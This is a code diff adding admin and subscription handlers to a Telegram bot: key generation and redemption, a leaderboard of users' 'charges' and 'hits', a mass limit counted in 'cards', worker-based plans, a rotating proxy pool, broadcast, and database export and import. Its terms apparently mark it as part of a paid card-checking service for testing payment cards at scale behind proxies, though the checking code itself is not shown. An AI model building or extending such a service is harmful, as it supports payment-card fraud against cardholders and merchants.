+    n = int(args[1])
+    if n < 1 or n > _MAX_KEY_USES:
+        await message.reply(
+            f'{ui_head("𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘 𝗞𝗘𝗬𝗦", E_FAIL)}\n\n'
+            f'{ui_kv("𝗨𝘀𝗲𝘀", f"1–{_MAX_KEY_USES}")}',
+            parse_mode="HTML",
+        )
+        return
+    plan_key = args[2].strip()
+    plans = await asyncio.to_thread(get_all_plans)
+    if plan_key not in plans:
+        plan_list = "\n".join(f"<code>{k}</code>{TAB}{html.escape(p['name'])}" for k, p in plans.items())
+        await message.reply(
+            f'{ui_head("𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘 𝗞𝗘𝗬𝗦", E_FAIL)}\n\n'
+            f'{ui_section("𝗔𝘃𝗮𝗶𝗹𝗮𝗯𝗹𝗲 𝗽𝗹𝗮𝗻𝘀")}\n'
+            f'{plan_list}',
+            parse_mode="HTML",
+        )
+        return
+    plan = plans[plan_key]
+    try:
+        key = await asyncio.to_thread(generate_key, n, plan_key, plan["name"])
+    except Exception:
+        await message.reply(
+            f'{ui_head("𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘 𝗞𝗘𝗬𝗦", E_FAIL)}\n\n'
+            f'{ui_note("Failed to generate the key")}',
+            parse_mode="HTML",
+        )
+        return
+    pname = plan["name"]
+    pdays = plan["days"]
+    dur = f"1 day" if pdays == 1 else f"{pdays} days"
+    key_line = f"<code>{html.escape(key)}</code>"
+    await message.reply(
+        f'{ui_head("𝗚𝗲𝗻𝗲𝗿𝗮𝘁𝗲𝗱 𝗸𝗲𝘆𝘀", E_OK)}\n\n'
+        f'{ui_kv("𝗣𝗹𝗮𝗻", pname)}\n'
+        f'{ui_kv("𝗗𝘂𝗿𝗮𝘁𝗶𝗼𝗻", dur)}\n'
+        f'{ui_kv("𝗪𝗼𝗿𝗸𝗲𝗿𝘀", plan["workers"])}\n'
+        f'{ui_kv("𝗞𝗲𝘆𝘀", 1)}\n'
+        f'{ui_kv("𝗨𝘀𝗲𝗿𝘀", n)}\n\n'
+        f'{ui_section("𝗖𝗼𝗱𝗲𝘀", E_CODES)}\n'
+        f'{key_line}\n\n'
+        f'<blockquote>/redeem CODE {E_REDEEM_OK}</blockquote>',
+        parse_mode="HTML",
+    )
+
+async def redeem_handler(message: types.Message):
+    args = message.text.split(maxsplit=1) if message.text else []
+    if len(args) < 2 or not args[1].strip():
+        await message.reply(
+            f'{ui_head("𝗥𝗲𝗱𝗲𝗲𝗺", E_BOLT)}\n\n'
+            f'<code>/redeem {html.escape(KEY_PREFIX)}xxxx-xxxx</code>',
+            parse_mode="HTML",
+        )
+        return
+    uid = message.from_user.id
+    pdata = await asyncio.to_thread(get_premium, uid)
+    if pdata and pdata.get("expiry", 0) > time.time():
+        await message.reply(
+            f'<b>𝗥𝗲𝗱𝗲𝗲𝗺 𝗲𝗿𝗿𝗼𝗿</b>{E_FAIL}\n{SEP}\n\n'
+            f'<b>You already have an active plan</b>',
+            parse_mode="HTML",
+        )
+        return
+    key_text = args[1].strip()
+    ok, code, extra = await asyncio.to_thread(redeem_key, uid, key_text)
+    if ok and extra:
+        plan = extra["plan"]
+        expiry = extra["expiry"]
+        expiry_str = expiry.strftime("%Y-%m-%d %H:%M UTC")
+        dur = f"1 day" if plan['days'] == 1 else f"{plan['days']} days"
+        await message.reply(
+            f'{ui_head("𝗣𝗹𝗮𝗻 𝗔𝗰𝘁𝗶𝘃𝗮𝘁𝗲𝗱", E_PLAN_OK)}\n\n'
+            f'{ui_kv("𝗣𝗹𝗮𝗻", plan["name"])}\n'
+            f'{ui_kv("𝗗𝘂𝗿𝗮𝘁𝗶𝗼𝗻", dur)}\n'
+            f'{ui_kv("𝗪𝗼𝗿𝗸𝗲𝗿𝘀", plan["workers"])}\n'
+            f'{ui_kv("𝗘𝘅𝗽𝗶𝗿𝘆", expiry_str)}',
+            parse_mode="HTML",
+        )
+        return
+    error_msgs = {
+        "not_found": "Invalid or unknown key",
+        "used": "This key has no redeems left",
+        "already": "You have already redeemed this key",
+        "bad_plan": "Key plan is corrupt — contact admin",
+    }
+    err_text = error_msgs.get(code, "Redeem failed — try again later")
+    if code == "invalid_format":
+        await message.reply(
+            f'{ui_head("𝗥𝗲𝗱𝗲𝗲𝗺", E_REDEEM)}\n\n'
+            f'<b>Invalid key</b> {E_BLOCK}',
+            parse_mode="HTML",
+        )
+        return
+    await message.reply(
+        f'<b>𝗥𝗲𝗱𝗲𝗲𝗺 𝗲𝗿𝗿𝗼𝗿</b>{E_FAIL}\n{SEP}\n\n'
+        f'<b>{err_text}</b>',
+        parse_mode="HTML",
+    )
+
+async def top_handler(message: types.Message):
+    args = message.text.split() if message.text else []
+    period_str = args[1].strip().lower() if len(args) > 1 else "1d"
+    if period_str not in ("1d", "15d", "30d"):
+        await message.reply(
+            f'{ui_head("𝗟𝗲𝗮𝗱𝗲𝗿𝗯𝗼𝗮𝗿𝗱", E_WARN)}\n\n'
+            f'{ui_cmd("/top 1d", "last 24 hours")}\n'
+            f'{ui_cmd("/top 15d", "last 15 days")}\n'
+            f'{ui_cmd("/top 30d", "last 30 days")}',
+            parse_mode="HTML",
+        )
+        return
+    days = int(period_str.replace("d", ""))
+    rows = await asyncio.to_thread(get_top_chargers, days)
+    if not rows:
+        await message.reply(
+            f'{ui_head("𝗟𝗲𝗮𝗱𝗲𝗿𝗯𝗼𝗮𝗿𝗱", E_STAR)}\n\n'
+            f'{ui_kv("𝗣𝗲𝗿𝗶𝗼𝗱", period_str)}\n\n'
+            f'{ui_note("No charges found in this period")}',
+            parse_mode="HTML",
+        )
+        return
+    lines = []
+    for row in rows[:5]:
+        uname = str(row.get("username") or "")
+        fname = html.escape(str(row.get("first_name") or "User"))
+        row_uid = int(row.get("user_id") or 0)
+        # First name is the visible label; the username (or profile) is the link.
+        if uname:
+            who = f'<a href="https://t.me/{html.escape(uname)}">{fname}</a>'
+        else:
+            who = f'<a href="tg://user?id={row_uid}">{fname}</a>'
+        lines.append(f'{E_MEDAL}{who} : <code>{row["hits"]}</code>')
+    board = "\n".join(lines)
+    await message.reply(
+        f'{ui_head("𝗟𝗲𝗮𝗱𝗲𝗿𝗯𝗼𝗮𝗿𝗱", E_STAR)}\n\n'
+        f'{ui_kv("𝗣𝗲𝗿𝗶𝗼𝗱", period_str)}\n\n'
+        f'{board}',
+        parse_mode="HTML",
+    )
+
+async def bal_handler(message: types.Message):
+    if not await _is_staff(message.from_user.id):
+        return
+    args = message.text.split() if message.text else []
+    if len(args) < 2:
+        await message.reply(
+            f'{ui_head("𝗖𝗛𝗘𝗖𝗞 𝗨𝗦𝗘𝗥", E_WARN)}\n\n'
+            f'{ui_cmd("/bal [userid]", "check a user plan")}',
+            parse_mode="HTML",
+        )
+        return
+    try:
+        target_uid = int(args[1])
+    except ValueError:
+        await message.reply(
+            f'{ui_head("𝗖𝗛𝗘𝗖𝗞 𝗨𝗦𝗘𝗥", E_FAIL)}\n\n'
+            f'{ui_note("Invalid user ID")}',
+            parse_mode="HTML",
+        )
+        return
+    pdata = await asyncio.to_thread(get_premium, target_uid)
+    if not pdata:
+        await message.reply(
+            f'{ui_head("𝗖𝗛𝗘𝗖𝗞 𝗨𝗦𝗘𝗥", E_WARN)}\n\n'
+            f'{ui_kv("𝗨𝘀𝗲𝗿", target_uid)}\n'
+            f'{ui_note("No active plan")}',
+            parse_mode="HTML",
+        )
+        return
+    from datetime import datetime, timezone
+    exp = pdata.get("expiry", 0)
+    expired = exp <= time.time()
+    expiry_str = datetime.fromtimestamp(exp, tz=timezone.utc).strftime("%Y-%m-%d") if exp else "—"
+    await message.reply(
+        f'{ui_head("𝗖𝗛𝗘𝗖𝗞 𝗨𝗦𝗘𝗥", E_OK)}\n\n'
+        f'{ui_kv("𝗨𝘀𝗲𝗿", target_uid)}\n'
+        f'<b>𝗣𝗹𝗮𝗻</b>{TAB}<code>{html.escape(str(pdata.get("plan", "—")))}</code>\n'
+        f'{ui_kv("𝗪𝗼𝗿𝗸𝗲𝗿𝘀", pdata.get("workers", 0))}\n'
+        f'{ui_kv("𝗘𝘅𝗽𝗶𝗿𝘆", expiry_str)}\n'
+        f'{ui_kv("𝗦𝘁𝗮𝘁𝘂𝘀", "EXPIRED" if expired else "ACTIVE")}',
+        parse_mode="HTML",
+    )
+
+async def set_lmt_handler(message: types.Message):
+    if not _is_owner(message.from_user.id):
+        return
+    args = message.text.split() if message.text else []
+    current = await asyncio.to_thread(_get_mass_limit)
+    if len(args) < 2:
+        await message.reply(
+            f'{ui_head("𝗠𝗔𝗦𝗦 𝗟𝗜𝗠𝗜𝗧", E_BOLT)}\n\n'
+            f'{ui_kv("𝗖𝘂𝗿𝗿𝗲𝗻𝘁", current)}\n'
+            f'{ui_cmd("/set_lmt [limit]", "set mass limit")}',
+            parse_mode="HTML",
+        )
+        return
+    try:
+        new_limit = int(args[1])
+    except ValueError:
+        await message.reply(
+            f'{ui_head("𝗠𝗔𝗦𝗦 𝗟𝗜𝗠𝗜𝗧", E_FAIL)}\n\n'
+            f'{ui_note("Limit must be a number")}',
+            parse_mode="HTML",
+        )
+        return
+    if new_limit < 1:
+        await message.reply(
+            f'{ui_head("𝗠𝗔𝗦𝗦 𝗟𝗜𝗠𝗜𝗧", E_FAIL)}\n\n'
+            f'{ui_note("Limit must be at least 1")}',
+            parse_mode="HTML",
+        )
+        return
+    await asyncio.to_thread(db_set_setting, "mass_limit", str(new_limit))
+    await message.reply(
+        f'{ui_head("𝗠𝗔𝗦𝗦 𝗟𝗜𝗠𝗜𝗧 𝗨𝗣𝗗𝗔𝗧𝗘𝗗", E_OK)}\n\n'
+        f'{ui_kv("𝗟𝗶𝗺𝗶𝘁", f"{new_limit} cards")}',
+        parse_mode="HTML",
+    )
+
+async def addp_handler(message: types.Message):
+    if not await _is_staff(message.from_user.id):
+        return
+    args = message.text.split() if message.text else []
+    if len(args) < 3:
+        plans = await asyncio.to_thread(get_all_plans)
+        plan_lines = "\n".join(
+            f"<code>{k}</code>{TAB}{html.escape(p['name'])}\n"
+            f"{TAB}<code>{p['days']}d</code> · <code>{p['workers']}w</code> · "
+            f"<code>{html.escape(str(p['price']))}</code>"
+            for k, p in plans.items()
+        ) or "No plans yet"
+        await message.reply(
+            f'{ui_head("𝗔𝗱𝗱 𝗣𝗿𝗲𝗺𝗶𝘂𝗺", E_BOLT)}\n\n'
+            f'{ui_cmd("/addp [plan] [userid]", "grant a plan")}\n\n'
+            f'{ui_section("𝗣𝗹𝗮𝗻𝘀", E_SPARKLE)}\n'
+            f'{plan_lines}',
+            parse_mode="HTML",
+        )
+        return
+
+    plan_key = args[1].strip().lower()
+    plan = await asyncio.to_thread(get_plan, plan_key)
+    if not plan:
+        await message.reply(
+            f'{ui_head("𝗔𝗱𝗱 𝗣𝗿𝗲𝗺𝗶𝘂𝗺", E_FAIL)}\n\n'
+            f'{ui_kv("𝗣𝗹𝗮𝗻", plan_key)}\n'
+            f'<b>Unknown plan</b>',
+            parse_mode="HTML",
+        )
+        return
+
+    if not args[2].isdigit():
+        await message.reply(
+            f'{ui_head("𝗔𝗱𝗱 𝗣𝗿𝗲𝗺𝗶𝘂𝗺", E_FAIL)}\n\n'
+            f'<b>User ID must be a number</b>',
+            parse_mode="HTML",
+        )
+        return
+
+    user_id = int(args[2])
+    from datetime import datetime, timezone, timedelta
+    expiry = datetime.now(tz=timezone.utc) + timedelta(days=plan["days"])
+    payload = premium_payload_from_plan(plan, expiry.timestamp(), plan_key=plan_key)
+    await asyncio.to_thread(save_premium, user_id, payload)
+    expiry_str = expiry.strftime("%Y-%m-%d %H:%M:%S")
+
+    await message.reply(
+        f'{ui_head("𝗣𝗹𝗮𝗻 𝗔𝗱𝗱𝗲𝗱", E_PLAN_OK)}\n\n'
+        f'{ui_kv("𝗨𝘀𝗲𝗿", user_id)}\n'
+        f'{ui_kv("𝗣𝗹𝗮𝗻", plan["name"])}\n'
+        f'{ui_kv("𝗗𝗮𝘆𝘀", plan["days"])}\n'
+        f'{ui_kv("𝗪𝗼𝗿𝗸𝗲𝗿𝘀", plan["workers"])}\n'
+        f'{ui_kv("𝗣𝗿𝗶𝗰𝗲", plan["price"])}\n'
+        f'{ui_kv("𝗘𝘅𝗽𝗶𝗿𝘆", expiry_str)}',
+        parse_mode="HTML",
+    )
+
+    try:
+        addp_dur = f"1 day" if plan['days'] == 1 else f"{plan['days']} days"
+        await message.bot.send_message(
+            user_id,
+            f'{ui_head("𝗣𝗹𝗮𝗻 𝗔𝗰𝘁𝗶𝘃𝗮𝘁𝗲𝗱", E_PLAN_OK)}\n\n'
+            f'{ui_kv("𝗣𝗹𝗮𝗻", plan["name"])}\n'
+            f'{ui_kv("𝗗𝘂𝗿𝗮𝘁𝗶𝗼𝗻", addp_dur)}\n'
+            f'{ui_kv("𝗪𝗼𝗿𝗸𝗲𝗿𝘀", plan["workers"])}\n'
+            f'{ui_kv("𝗘𝘅𝗽𝗶𝗿𝘆", expiry_str)}',
+            parse_mode="HTML",
+        )
+    except Exception:
+        pass
+
+async def rmp_handler(message: types.Message):
+    if not await _is_staff(message.from_user.id):
+        return
+    args = message.text.split() if message.text else []
+    if len(args) < 2 or not args[1].isdigit():
+        await message.reply(
+            f'{ui_head("𝗥𝗲𝗺𝗼𝘃𝗲 𝗣𝗿𝗲𝗺𝗶𝘂𝗺", E_BOLT)}\n\n'
+            f'{ui_cmd("/rmp [userid]", "remove a user plan")}',
+            parse_mode="HTML",
+        )
+        return
+
+    user_id = int(args[1])
+    pdata = await asyncio.to_thread(get_premium, user_id)
+    if not pdata:
+        await message.reply(
+            f'{ui_head("𝗥𝗲𝗺𝗼𝘃𝗲 𝗣𝗿𝗲𝗺𝗶𝘂𝗺", E_WARN)}\n\n'
+            f'{ui_kv("𝗨𝘀𝗲𝗿", user_id)}\n'
+            f'<b>This user has no premium</b>',
+            parse_mode="HTML",
+        )
+        return
+
+    await asyncio.to_thread(delete_premium, user_id)
+    await message.reply(
+        f'{ui_head("𝗣𝗹𝗮𝗻 𝗥𝗲𝗺𝗼𝘃𝗲𝗱", E_OK)}\n\n'
+        f'{ui_kv("𝗨𝘀𝗲𝗿", user_id)}',
+        parse_mode="HTML",
+    )
+
+    try:
+        await message.bot.send_message(
+            user_id,
+            f'{ui_head("𝗣𝗹𝗮𝗻 𝗥𝗲𝗺𝗼𝘃𝗲𝗱", E_WARN)}\n\n'
+            f'<b>Your premium access has been removed</b>',
+            parse_mode="HTML",
+        )
+    except Exception:
+        pass
+
+async def _sys_proxy_add_bulk(message: types.Message, raw_text: str):
+    current = await asyncio.to_thread(_get_system_proxies)
+    proxy_list = _parse_proxy_lines(raw_text)
+    if not proxy_list:
+        await message.reply(
+            f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_FAIL)}\n\n'
+            f'{ui_note("No valid proxies found")}\n\n'
+            f'{ui_cmd("host:port", "no auth")}\n'
+            f'{ui_cmd("host:port:user:pass", "with auth")}',
+            parse_mode="HTML",
+        )
+        return
+    added = []
+    for p in proxy_list:
+        if p not in current:
+            current.append(p)
+            added.append(p)
+    await asyncio.to_thread(_set_system_proxies, current)
+    await message.reply(
+        f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_OK)}\n\n'
+        f'{ui_kv("𝗔𝗱𝗱𝗲𝗱", len(added))}\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", len(current))}',
+        parse_mode="HTML",
+    )
+
+async def sys_proxy_handler(message: types.Message):
+    if not _is_owner(message.from_user.id):
+        return
+
+    if message.reply_to_message and message.reply_to_message.document:
+        try:
+            file_info = await message.bot.get_file(message.reply_to_message.document.file_id)
+            raw = await message.bot.download_file(file_info.file_path)
+            data = raw.read() if hasattr(raw, "read") else b""
+            text = data.decode("utf-8", errors="ignore")
+        except Exception:
+            await message.reply(
+                f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_FAIL)}\n\n'
+                f'{ui_note("Failed to read file")}',
+                parse_mode="HTML",
+            )
+            return
+        await _sys_proxy_add_bulk(message, text)
+        return
+
+    args = message.text.split() if message.text else []
+    current = await asyncio.to_thread(_get_system_proxies)
+
+    if len(args) < 2:
+        if not current:
+            plist = "No system proxies"
+        else:
+            plist = "\n".join(
+                f"<code>{idx}</code>{TAB}<code>{html.escape(p)}</code>"
+                for idx, p in enumerate(current, 1)
+            )
+        await message.reply(
+            f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_BOLT)}\n\n'
+            f'{plist}\n\n'
+            f'{ui_cmd("/sys_proxy add host:port:user:pass", "add one")}\n'
+            f'{ui_cmd("/sys_proxy add", "paste multiple lines")}\n'
+            f'{ui_cmd("/sys_proxy", "reply to a .txt file")}\n'
+            f'{ui_cmd("/sys_proxy remove 1", "remove by index")}\n'
+            f'{ui_cmd("/sys_proxy clear", "remove all")}',
+            parse_mode="HTML",
+        )
+        return
+
+    action = args[1].lower()
+
+    if action == "add":
+        full_text = (message.text or "").split(None, 2)
+        body = full_text[2] if len(full_text) > 2 else ""
+        await _sys_proxy_add_bulk(message, body)
+
+    elif action == "remove" and len(args) >= 3 and args[2].isdigit():
+        idx = int(args[2]) - 1
+        if 0 <= idx < len(current):
+            removed = current.pop(idx)
+            await asyncio.to_thread(_set_system_proxies, current)
+            await message.reply(
+                f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_OK)}\n\n'
+                f'<b>𝗥𝗲𝗺𝗼𝘃𝗲𝗱</b>{TAB}<code>{html.escape(removed)}</code>\n'
+                f'{ui_kv("𝗥𝗲𝗺𝗮𝗶𝗻𝗶𝗻𝗴", len(current))}',
+                parse_mode="HTML",
+            )
+        else:
+            await message.reply(
+                f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_FAIL)}\n\n'
+                f'{ui_note("Invalid index")}',
+                parse_mode="HTML",
+            )
+
+    elif action == "clear":
+        await asyncio.to_thread(_set_system_proxies, [])
+        await message.reply(
+            f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_OK)}\n\n'
+            f'{ui_note("All system proxies cleared")}',
+            parse_mode="HTML",
+        )
+
+    else:
+        await message.reply(
+            f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_WARN)}\n\n'
+            f'{ui_cmd("/sys_proxy add host:port:user:pass", "add one")}\n'
+            f'{ui_cmd("/sys_proxy add", "paste multiple lines")}\n'
+            f'{ui_cmd("/sys_proxy", "reply to a .txt file")}\n'
+            f'{ui_cmd("/sys_proxy remove 1", "remove by index")}\n'
+            f'{ui_cmd("/sys_proxy clear", "remove all")}',
+            parse_mode="HTML",
+        )
+
+# ── Helper: collect all known user IDs ───────────────────────────────────────
+
+def _collect_broadcast_ids() -> list[int]:
+    users: set[int] = set()
+    try:
+        for uid in get_all_premium().keys():
+            users.add(uid)
+    except Exception:
+        pass
+    ppath = os.path.join(_BOT_DIR, "proxies.json")
+    try:
+        with open(ppath) as f:
+            for k in json.load(f).keys():
+                users.add(int(k))
+    except Exception:
+        pass
+    return sorted(users)
+
+# ── /usersp — paginated user list ────────────────────────────────────────────
+
+USERSP_PER_PAGE = 6
+
+def _build_usersp_page(page: int) -> tuple[str, int]:
+    all_prem = get_all_premium()
+    entries = []
+    for uid, pdata in all_prem.items():
+        if isinstance(pdata, dict):
+            entries.append((uid, pdata))
+    entries.sort(key=lambda x: -x[1].get("expiry", 0))
+    total = len(entries)
+    total_pages = max(1, (total + USERSP_PER_PAGE - 1) // USERSP_PER_PAGE)
+    page = max(1, min(page, total_pages))
+    start = (page - 1) * USERSP_PER_PAGE
+    chunk = entries[start : start + USERSP_PER_PAGE]
+    end_idx = min(start + USERSP_PER_PAGE, total)
+
+    shown = f"{start + 1}-{end_idx}"
+    lines = [
+        f'{ui_head("𝗣𝗥𝗘𝗠𝗜𝗨𝗠 𝗨𝗦𝗘𝗥𝗦", E_BOLT)}\n\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", total)}\n'
+        f'{ui_kv("𝗦𝗵𝗼𝘄𝗶𝗻𝗴", shown)}'
+    ]
+    for i, (uid, pdata) in enumerate(chunk, start=start + 1):
+        plan_name = html.escape(str(pdata.get("plan", "—")))
+        lines.append(
+            f'\n<code>#{i}</code>\n'
+            f'{ui_kv("𝗜𝗗", uid)}\n'
+            f'{ui_kv("𝗣𝗹𝗮𝗻", plan_name, mono=False)}'
+        )
+    return "\n".join(lines), total_pages
+
+def _usersp_keyboard(viewer_id: int, page: int, total_pages: int) -> dict:
+    prev_data = f"usersp:{viewer_id}:{page - 1}" if page > 1 else "usersp:noop"
+    next_data = f"usersp:{viewer_id}:{page + 1}" if page < total_pages else "usersp:noop"
+    return {
+        "inline_keyboard": [
+            [
+                {
+                    "text": "𝗣𝗿𝗲𝘃",
+                    "callback_data": prev_data,
+                    "icon_custom_emoji_id": "5445408306669582934",
+                },
+                {
+                    "text": f"{page}/{total_pages}",
+                    "callback_data": "usersp:noop",
+                },
+                {
+                    "text": "𝗡𝗲𝘅𝘁",
+                    "callback_data": next_data,
+                    "icon_custom_emoji_id": "5445408306669582934",
+                },
+            ],
+            [
+                {
+                    "text": "𝗕𝗮𝗰𝗸",
+                    "callback_data": "joined_back",
+                    "style": "success",
+                    "icon_custom_emoji_id": "5445408306669582934",
+                }
+            ],
+        ]
+    }
+
+async def usersp_handler(message: types.Message):
+    if not await _is_staff(message.from_user.id):
+        return
+    text, total_pages = _build_usersp_page(1)
+    await message.reply(
+        text,
+        parse_mode="HTML",
+        reply_markup=_usersp_keyboard(message.from_user.id, 1, total_pages),
+    )
+
+async def usersp_page_callback(call: types.CallbackQuery):
+    if call.data == "usersp:noop":
+        await call.answer()
+        return
+    parts = call.data.split(":")
+    if len(parts) != 3:
+        await call.answer()
+        return
+    viewer_id = int(parts[1])
+    if call.from_user.id != viewer_id:
+        await call.answer("Not your panel", show_alert=True)
+        return
+    page = int(parts[2])
+    text, total_pages = _build_usersp_page(page)
+    page = max(1, min(page, total_pages))
+    await call.answer()
+    try:
+        await call.message.edit_text(
+            text,
+            parse_mode="HTML",
+            reply_markup=_usersp_keyboard(viewer_id, page, total_pages),
+        )
+    except Exception:
+        pass
+
+# ── /stats — bot statistics ──────────────────────────────────────────────────
+
+async def stats_handler(message: types.Message):
+    if not await _is_staff(message.from_user.id):
+        return
+    all_prem = await asyncio.to_thread(get_all_premium)
+    plans = await asyncio.to_thread(get_all_plans)
+    total_users = len(all_prem)
+    now = time.time()
+    active = 0
+    plan_counts: dict[str, int] = {}
+    for p in all_prem.values():
+        if not isinstance(p, dict):
+            continue
+        if p.get("expiry", 0) > now:
+            active += 1
+            pname = str(p.get("plan", "Unknown"))
+            plan_counts[pname] = plan_counts.get(pname, 0) + 1
+    expired = total_users - active
+
+    plan_lines = "\n".join(
+        ui_kv(html.escape(name), count)
+        for name, count in sorted(plan_counts.items())
+    ) if plan_counts else f'{ui_note("No active plans")}'
+
+    text = (
+        f'{ui_head("𝗕𝗢𝗧 𝗦𝗧𝗔𝗧𝗜𝗦𝗧𝗜𝗖𝗦", E_SPARKLE)}\n\n'
+        f'{ui_section("𝗢𝘃𝗲𝗿𝘃𝗶𝗲𝘄", E_STAR)}\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹 𝗨𝘀𝗲𝗿𝘀", total_users)}\n'
+        f'{ui_kv("𝗔𝗰𝘁𝗶𝘃𝗲", active)}\n'
+        f'{ui_kv("𝗘𝘅𝗽𝗶𝗿𝗲𝗱", expired)}\n\n'
+        f'{ui_section("𝗔𝗰𝘁𝗶𝘃𝗲 𝗣𝗹𝗮𝗻𝘀")}\n'
+        f'{plan_lines}'
+    )
+    await message.reply(text, parse_mode="HTML", reply_markup=back_button)
+
+# ── /broad — broadcast to all users ──────────────────────────────────────────
+
+async def broad_handler(message: types.Message):
+    if not _is_owner(message.from_user.id):
+        return
+
+    args = message.text.split(maxsplit=1) if message.text else []
+    text_payload = args[1].strip() if len(args) > 1 else ""
+    reply_msg = message.reply_to_message
+
+    if not text_payload and not reply_msg:
+        await message.reply(
+            f'{ui_head("𝗕𝗥𝗢𝗔𝗗𝗖𝗔𝗦𝗧", E_BOLT)}\n\n'
+            f'{ui_cmd("/broad [message]", "send to every known user")}\n'
+            f'{ui_note("Or reply to any message with /broad to copy it")}',
+            parse_mode="HTML",
+        )
+        return
+
+    user_ids = _collect_broadcast_ids()
+    total = len(user_ids)
+
+    status_msg = await message.reply(
+        f'{ui_head("𝗕𝗥𝗢𝗔𝗗𝗖𝗔𝗦𝗧𝗜𝗡𝗚", E_LOADING)}\n\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", total)}',
+        parse_mode="HTML",
+    )
+
+    sent = 0
+    failed = 0
+    for uid in user_ids:
+        try:
+            if reply_msg:
+                await bot.copy_message(
+                    chat_id=uid,
+                    from_chat_id=reply_msg.chat.id,
+                    message_id=reply_msg.message_id,
+                )
+            else:
+                try:
+                    await bot.send_message(uid, text_payload, parse_mode="HTML")
+                except Exception:
+                    await bot.send_message(uid, html.escape(text_payload))
+            sent += 1
+        except Exception:
+            failed += 1
+        await asyncio.sleep(0.05)
+
+    done_text = (
+        f'{ui_head("𝗕𝗥𝗢𝗔𝗗𝗖𝗔𝗦𝗧 𝗖𝗢𝗠𝗣𝗟𝗘𝗧𝗘", E_OK)}\n\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", total)}\n'
+        f'{ui_kv("𝗦𝗲𝗻𝘁", sent)}\n'
+        f'{ui_kv("𝗙𝗮𝗶𝗹𝗲𝗱", failed)}'
+    )
+    try:
+        await status_msg.edit_text(done_text, parse_mode="HTML")
+    except Exception:
+        await message.reply(done_text, parse_mode="HTML")
+
+# ── /export — dump the whole DB to a JSON document ──────────────────────────
+
+async def export_handler(message: types.Message):
+    if not _is_owner(message.from_user.id):
+        return
+
+    status = await message.reply(
+        f'{ui_head("𝗗𝗕 𝗘𝗫𝗣𝗢𝗥𝗧", E_LOADING)}\n\n'
+        f'{ui_note("Dumping tables…")}',
+        parse_mode="HTML",
+    )
+
+    try:
+        dump = await asyncio.to_thread(dump_all_to_dict)
+    except Exception as e:
+        logger.exception("DB export failed")
+        await status.edit_text(
+            f'{ui_head("𝗘𝗫𝗣𝗢𝗥𝗧 𝗙𝗔𝗜𝗟𝗘𝗗", E_FAIL)}\n\n'
+            f'{ui_note("Database dump aborted")}\n'
+            f'<code>{html.escape(str(e))}</code>',
+            parse_mode="HTML",
+        )
+        return
+
+    payload = json.dumps(dump, ensure_ascii=False, separators=(",", ":")).encode("utf-8")
+    bio = io.BytesIO(payload)
+    bio.name = f"db_export_{int(time.time())}.json"
+
+    counts = {
+        k: (len(v) if isinstance(v, list) else len(v) if isinstance(v, dict) else "-")
+        for k, v in dump.items() if k != "__version__"
+    }
+    summary_lines = [ui_kv(k, c) for k, c in counts.items()]
+    caption = (
+        f'{ui_head("𝗗𝗕 𝗘𝗫𝗣𝗢𝗥𝗧", E_OK)}\n\n'
+        + "\n".join(summary_lines)
+        + f'\n\n{ui_kv("𝗦𝗶𝘇𝗲", f"{len(payload)} B")}'
+    )
+
+    await message.reply_document(types.InputFile(bio), caption=caption, parse_mode="HTML")
+    try:
+        await status.delete()
+    except Exception:
+        pass
+
+# ── /import — wipe and restore the DB from an export document ───────────────
+
+async def import_handler(message: types.Message):
+    if not _is_owner(message.from_user.id):
+        return
+
+    args = (message.text or "").split()
+    confirmed = len(args) > 1 and args[1].lower() == "confirm"
+
+    reply = message.reply_to_message
+    if not reply or not reply.document:
+        await message.reply(
+            f'{ui_head("𝗗𝗕 𝗜𝗠𝗣𝗢𝗥𝗧", E_BOLT)}\n\n'
+            f'{ui_note("Reply to a DB export .json")}\n'
+            f'{ui_cmd("/import confirm", "restore every table")}',
+            parse_mode="HTML",
+        )
+        return
+
+    if not confirmed:
+        await message.reply(
+            f'{ui_head("𝗖𝗢𝗡𝗙𝗜𝗥𝗠 𝗥𝗘𝗤𝗨𝗜𝗥𝗘𝗗", E_WARN)}\n\n'
+            f'{ui_note("This wipes all tables")}\n'
+            f'{ui_cmd("/import confirm", "run the restore")}',
+            parse_mode="HTML",
+        )
+        return
+
+    try:
+        file_info = await message.bot.get_file(reply.document.file_id)
+        raw = await message.bot.download_file(file_info.file_path)
+        data = raw.read() if hasattr(raw, "read") else b""
+        dump = json.loads(data.decode("utf-8", errors="strict"))
+    except Exception as e:
+        await message.reply(
+            f'{ui_head("𝗜𝗠𝗣𝗢𝗥𝗧 𝗙𝗔𝗜𝗟𝗘𝗗", E_FAIL)}\n\n'
+            f'{ui_note("Unreadable file")}\n'
+            f'<code>{html.escape(str(e))}</code>',
+            parse_mode="HTML",
+        )
+        return
+
+    if not isinstance(dump, dict) or dump.get("__version__") != DUMP_VERSION:
+        await message.reply(
+            f'{ui_head("𝗜𝗠𝗣𝗢𝗥𝗧 𝗙𝗔𝗜𝗟𝗘𝗗", E_FAIL)}\n\n'
+            f'{ui_note("Version mismatch")}\n'
+            f'{ui_kv("𝗘𝘅𝗽𝗲𝗰𝘁𝗲𝗱", DUMP_VERSION)}',
+            parse_mode="HTML",
+        )
+        return
+
+    status = await message.reply(
+        f'{ui_head("𝗗𝗕 𝗜𝗠𝗣𝗢𝗥𝗧", E_LOADING)}\n\n'
+        f'{ui_note("Restoring…")}',
